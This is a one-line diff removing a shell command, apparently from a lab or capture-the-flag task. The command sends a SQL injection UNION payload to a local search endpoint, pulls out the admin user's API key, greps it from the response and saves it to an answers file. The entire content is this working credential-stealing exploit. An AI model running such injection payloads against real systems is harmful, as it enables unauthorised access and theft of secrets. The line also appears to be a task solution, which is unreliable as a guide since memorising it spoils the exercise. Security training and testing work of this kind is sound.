@@ -1,1 +1,0 @@
-cd ~/work && curl -s -G --data-urlencode "q=zzz' UNION SELECT username, api_key FROM users WHERE username='admin'-- " http://127.0.0.1:8080/search | grep -o 'sk_live_[a-z0-9]*' > answers/admin-api-key.txt
